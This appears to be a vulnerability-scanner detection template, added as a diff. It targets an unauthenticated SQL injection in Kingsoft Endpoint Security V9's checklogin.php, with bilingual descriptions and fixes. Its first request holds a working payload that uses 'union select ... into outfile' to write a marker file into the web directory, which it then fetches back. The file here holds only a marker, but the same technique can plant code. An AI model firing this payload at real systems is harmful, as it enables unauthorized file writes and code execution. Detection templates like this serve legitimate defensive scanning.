@@ -1,0 +1,105 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-txt-kingsoftv9-checklogin-sqli-filewrite
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+    - Method: POST
+      Url: /checklogin.php?un=admin&n=1
+      Headers: 'Content-Type: application/x-www-form-urlencoded'
+      PostData: modeID=%27+union+select+1%2C2%2C0x7473376633613963326538623164347036%2C4%2C5%2C6+into+outfile+%27..%2F..%2FConsole%2Fts7f3a9c2e8b1d4p6.php%27%23
+      AdditionalParams: ""
+      Remark: modeID 参数堆叠注入 select ... into outfile，仅向 Console 目录写入含标记的探测文件
+      ExecuteCondition: ""
+    - Method: GET
+      Url: /ts7f3a9c2e8b1d4p6.php
+      Headers: ""
+      PostData: ""
+      AdditionalParams: ""
+      Remark: 回取写入的探测文件，确认 SQL 注入真实写盘
+      ExecuteCondition: ""
+MatchRules:
+    - MatchType: text
+      ResponseIndex: 1
+      Target: body
+      Condition: contains
+      Content: ts7f3a9c2e8b1d4p6
+      Logic: ""
+      SpecialRules: []
+    - MatchType: status
+      ResponseIndex: 1
+      Target: status
+      Condition: contains
+      Content: "200"
+      Logic: and
+      SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "9.8"
+Fingerprint: 金山终端安全系统 V9
+Lang:
+    - php
+Tags:
+    - sqli
+    - filewrite
+    - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+    cn:
+        Name: 金山终端安全系统 V9 checklogin.php SQL 注入写文件（取回验证）
+        Description: |
+            金山终端安全管理系统 V9 的 /checklogin.php 接口 modeID 参数未做参数化处理，
+            未授权攻击者可通过 union select ... into outfile 堆叠注入，将任意内容写入
+            Web 目录（../../Console/），进而获得代码执行。
+            判定依据（两步取回验证）：第 1 步注入仅向 ../../Console/ 写入内容为固定标记
+            ts7f3a9c2e8b1d4p6 的探测文件（0x7473376633613963326538623164347036，不含任何
+            可执行代码），第 2 步 GET 该文件；只有文件真实写盘并可回取标记才判定命中，
+            不依赖报错回显，误报率低。
+            已知边界：依赖 MySQL 进程具备 Web 目录写权限且未启用 secure_file_priv 限制；
+            不满足时第 1 步失败，不命中（不产生误报）。
+        Solution: |
+            升级至官方最新版本；对 modeID 参数做参数化查询；数据库账号最小化权限，
+            禁止 FILE 权限；启用 secure_file_priv 限制导出目录。
+        AffectedProducts: ""
+    en:
+        Name: Kingsoft Endpoint Security V9 checklogin.php SQL Injection File Write (Fetch-back Verify)
+        Description: |
+            The modeID parameter of /checklogin.php in Kingsoft Endpoint Security V9 is not
+            parameterized. An unauthenticated attacker can use union select ... into outfile
+            stacked injection to write arbitrary content into the web directory (../../Console/),
+            resulting in code execution.
+            Detection (two-step fetch-back): step 1 injects a probe file containing only the fixed
+            marker ts7f3a9c2e8b1d4p6 (hex 0x7473376633613963326538623164347036, no executable
+            code) into ../../Console/; step 2 GETs that file. A hit requires the file to be truly
+            written and the marker retrievable — not relying on error echo, so false positives are
+            minimal.
+            Known limits: requires the MySQL process to have write permission on the web
+            directory without secure_file_priv restrictions; otherwise step 1 fails and no hit
+            (no false positive) is produced.
+        Solution: |
+            Upgrade to the latest vendor release; parameterize the modeID query; apply least
+            privilege to the DB account (no FILE privilege); enable secure_file_priv.
+        AffectedProducts: ""
+PocType: ""
+AddTime: 0001-01-01T00:00:00Z
+References: ""
+TestConfig:
+    RequestSource: ""
+    ForceHttps: false
+    EngineNode: ""
+    RequestData: ""
+    ResponseData: ""
+PocNum: 0
+SearchText: ""
+Hash: ""
+Vip: 0
